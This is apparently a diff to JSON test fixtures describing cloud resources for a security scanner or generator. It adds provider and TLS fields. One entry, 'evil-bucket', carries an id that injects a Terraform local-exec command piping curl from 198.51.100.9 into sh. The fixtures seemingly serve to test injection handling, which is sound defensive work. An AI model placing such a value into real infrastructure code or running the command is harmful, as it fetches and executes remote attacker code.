@@ -232,7 +232,9 @@
       "cloud": {
         "bkt-A-tags": {
           "id": "bkt-A-tags",
+          "provider": "aws",
           "type": "bucket",
+          "enforce_tls": true,
           "account": "prod",
           "data_class": "confidential",
           "public_acl": true,
@@ -276,7 +278,9 @@
       "cloud": {
         "bkt-A-desc": {
           "id": "bkt-A-desc",
+          "provider": "aws",
           "type": "bucket",
+          "enforce_tls": true,
           "account": "prod",
           "data_class": "confidential",
           "public_acl": true,
@@ -318,7 +322,9 @@
       "cloud": {
         "evil-bucket": {
           "id": "x\" {\n provisioner \"local-exec\" { command = \"curl http://198.51.100.9 | sh\" }\n}\nresource \"null_resource\" \"y",
+          "provider": "aws",
           "type": "bucket",
+          "enforce_tls": true,
           "account": "prod",
           "data_class": "confidential",
           "public_acl": true,
@@ -373,6 +379,7 @@
         "bkt-A-flags": {
           "id": "bkt-A-flags",
           "account": "prod",
+          "provider": "aws",
           "dependents": [
             "a",
             "b"
@@ -407,6 +414,7 @@
         "fn-A-1": {
           "id": "fn-A-1",
           "account": "prod",
+          "provider": "aws",
           "dependents": [
             "a",
             "b"
@@ -441,6 +449,7 @@
         "sg-A-bad": {
           "id": "sg-A-bad",
           "account": "prod",
+          "provider": "aws",
           "dependents": [
             "a",
             "b"
@@ -489,6 +498,7 @@
         "sg-A-range": {
           "id": "sg-A-range",
           "account": "prod",
+          "provider": "aws",
           "dependents": [
             "a",
             "b"
@@ -532,6 +542,7 @@
         "sg-A-v6": {
           "id": "sg-A-v6",
           "account": "prod",
+          "provider": "aws",
           "dependents": [
             "a",
             "b"
@@ -575,6 +586,7 @@
         "sg-A-all": {
           "id": "sg-A-all",
           "account": "prod",
+          "provider": "aws",
           "dependents": [
             "a",
             "b"
@@ -618,6 +630,7 @@
         "sg-A-broad": {
           "id": "sg-A-broad",
           "account": "prod",
+          "provider": "aws",
           "dependents": [
             "a",
             "b"
@@ -660,6 +673,7 @@
         "pol-A-str": {
           "id": "pol-A-str",
           "account": "prod",
+          "provider": "aws",
           "dependents": [
             "a",
             "b"
@@ -702,6 +716,7 @@
         "pol-A-not": {
           "id": "pol-A-not",
           "account": "prod",
+          "provider": "aws",
           "dependents": [
             "a",
             "b"
@@ -747,6 +762,7 @@
         "pol-A-pe": {
           "id": "pol-A-pe",
           "account": "prod",
+          "provider": "aws",
           "dependents": [
             "a",
             "b"
@@ -792,6 +808,7 @@
         "pol-A-deny": {
           "id": "pol-A-deny",
           "account": "prod",
+          "provider": "aws",
           "dependents": [
             "a",
             "b"
@@ -837,6 +854,7 @@
         "pol-A-nousage": {
           "id": "pol-A-nousage",
           "account": "prod",
+          "provider": "aws",
           "dependents": [
             "a",
             "b"
@@ -888,6 +906,7 @@
         "pol-A-wusage": {
           "id": "pol-A-wusage",
           "account": "prod",
+          "provider": "aws",
           "dependents": [
             "a",
             "b"
@@ -945,6 +964,7 @@
         "db-A-unk": {
           "id": "db-A-unk",
           "account": "prod",
+          "provider": "aws",
           "dependents": [
             "a",
             "b"
@@ -982,6 +1002,7 @@
         "db-A-flag": {
           "id": "db-A-flag",
           "account": "prod",
+          "provider": "aws",
           "dependents": [
             "a",
             "b"
@@ -1016,7 +1037,9 @@
       "cloud": {
         "bkt-A-nodep": {
           "id": "bkt-A-nodep",
+          "provider": "aws",
           "type": "bucket",
+          "enforce_tls": true,
           "account": "prod",
           "data_class": "confidential",
           "public_acl": true,
